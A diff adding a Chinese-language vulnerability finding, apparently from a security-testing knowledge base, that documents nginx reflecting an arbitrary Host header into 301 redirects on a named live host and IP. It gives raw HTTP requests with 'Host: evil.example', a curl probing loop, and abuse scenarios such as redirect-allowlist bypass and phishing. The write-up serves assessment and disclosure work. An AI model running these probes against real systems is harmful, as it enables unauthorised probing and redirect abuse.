@@ -1,0 +1,124 @@
+# nginx 目录补斜杠 301 Location 反射任意 Host 头
+
+目标：test.anchormcn.com（18.183.44.145:443，Server: nginx）
+
+## 前置条件
+
+1. nginx 直接托管站点，请求目录路径不带尾斜杠时由 nginx 内部补斜杠并返回 301。
+2. `absolute_redirect` 未关闭（默认 on），Location 用 `$host`（请求 Host 头，已去端口/小写化）拼接。
+3. 请求方能够自行设置 Host 头：curl、代理、服务端请求原语（SSRF / 服务端抓取）、
+   或任何把用户输入带进 Host 的中间件。TLS 的 SNI 与 URL 仍保持目标域名即可，只改 Host 头不影响握手。
+
+## 判定（四发）
+
+### 1) 基线 —— 确认该路径本来就会 301
+
+```http
+GET /assets HTTP/1.1
+Host: test.anchormcn.com
+User-Agent: Mozilla/5.0
+Connection: keep-alive
+
+HTTP/1.1 301 Moved Permanently
+Server: nginx
+Content-Type: text/html
+Content-Length: 162
+Location: https://test.anchormcn.com/assets/
+Cache-Control: no-cache, no-store, must-revalidate
+```
+
+### 2) 阳性 —— Host 头被原样反射进 Location
+
+```http
+GET /assets HTTP/1.1
+Host: evil.example
+User-Agent: Mozilla/5.0
+Connection: keep-alive
+
+HTTP/1.1 301 Moved Permanently
+Location: https://evil.example/assets/
+Content-Length: 162
+```
+
+### 3) 阴性对照 —— 排除 X-Forwarded-Host
+
+```http
+GET /assets HTTP/1.1
+Host: test.anchormcn.com
+X-Forwarded-Host: xfh.evil.example
+User-Agent: Mozilla/5.0
+
+HTTP/1.1 301 Moved Permanently
+Location: https://test.anchormcn.com/assets/
+```
+
+→ 取值来自真实 Host 头（`$host`），XFH 不参与。
+
+### 4) 归属确认 —— 同 IP 多 vhost，Host 决定内容
+
+```http
+GET / HTTP/1.1
+Host: evil.example
+
+HTTP/1.1 200 OK
+Content-Length: 398
+ETag: "69fc04bb-18e"
+Last-Modified: Thu, 07 May 2026 03:19:23 GMT
+```
+
+同一 IP 上未配置的 Host（evil.example / anchormcn.com / iface.anchormcn.com）与直连 IP
+都落到 nginx default_server，返回另一应用（398B）；Host: test.anchormcn.com 的根路径
+返回的是 1983B 的另一页面（ETag "6ad11ba7-7bf"）。
+
+注意归属陷阱：301 响应体是 nginx 内置的 162 字节页面，没有站点指纹，无法据此判断是
+test vhost 还是 default vhost 生成的。复测 `/assets/` 时两种 Host 都返回 403（autoindex off），
+说明两个 vhost 都存在 /assets 目录、都使用同样的 `$host` 301 逻辑。**结论不受影响：
+无论哪个 vhost，Location 都由请求 Host 拼接。**
+
+## 判据
+
+- Location 的主机名与请求 Host 完全一致；
+- 换一个从未出现过的 Host（如 evil2.example）仍被原样反射；
+- 加 X-Forwarded-Host 不改变结果。
+三条同时满足 ⇒ 成立。
+
+## curl 一把梭
+
+```bash
+T=https://test.anchormcn.com
+curl -sS -i --noproxy '*'                "$T/assets" | grep -iE '^(HTTP/|location:)'   # 基线
+curl -sS -i --noproxy '*' -H 'Host: evil.example' "$T/assets" | grep -iE '^(HTTP/|location:)'  # 阳性
+curl -sS -i --noproxy '*' -H 'X-Forwarded-Host: xfh.evil.example' "$T/assets" | grep -iE '^(HTTP/|location:)'  # 对照
+curl -sS -i --noproxy '*' -H 'Host: evil.example' "$T/" | head -8                     # default vhost
+# 批量找同链路上还会 301 的目录
+for p in /assets /static /admin /api; do
+  printf '%s ' "$p"; curl -sS -o /dev/null -D - --noproxy '*' -H 'Host: evil.example' "$T$p" \
+    | grep -i '^location:' || echo 'no-301'
+done
+```
+
+## 影响与边界
+
+- 危害面：可控 Host 头时把 301 指向任意外域 —— 钓鱼跳板、OAuth/支付/邮件回跳白名单绕过、
+  与 SSRF / 服务端抓取 / 反代链路组合时污染下游取到的绝对 URL。
+- **不能升级为缓存投毒**：该 vhost 无 CDN/共享缓存（无 Via / X-Cache / Age），
+  HTML 与 301 均带 `Cache-Control: no-cache, no-store, must-revalidate`。
+  换到带 CDN 的同类站点时要重新判定「缓存键是否包含 Host」。
+- 浏览器正常访问无法改 Host，所以不是「发链接就跳」的反射型开放重定向，评级低危（CWE-644）。
+- 与 mathwallet.org 同族案例（kb id 803）的差异：本例 scheme 保留 `https`，
+  未像 mathwallet 那样被强制降级为 `http://`；两者 301 逻辑一致。
+
+## 失败时的常见原因
+
+- 本地 HTTP 代理按 Host 分流，请求没到源站 → `--noproxy '*'` 或 `--connect-to` 固定源站。
+- 用浏览器 / 普通 URL 访问：Host 恒为站点自身，只会看到本站 Location。
+- 测了带尾斜杠的 URL（`/assets/` 直接 403/200，不触发补斜杠 301）。
+- 目标已改成相对跳转（`Location: /assets/`）或 `absolute_redirect off`。
+- nginx 配了 server_name 白名单 + 显式 rewrite/return，或前置 CDN 改写 Host（421/400）。
+
+## 实测记录
+
+- 时间：2026-11-10 14:39–14:40 UTC；本机 Linux curl，`--noproxy '*'` 直连 18.183.44.145:443。
+- 复测：2026-11-10 入库前再次验证 `Host: evil2.example` → `Location: https://evil2.example/assets/`。
+- 原始报文：`/opt/artex/data/tasks/229/i17188/20261110-223428/resp_13_301_host_evil.txt`、
+  `resp_14_301_baseline.txt`、`resp_15_defaultvhost.txt`、`resp_17_options_asterisk_direct.txt`。
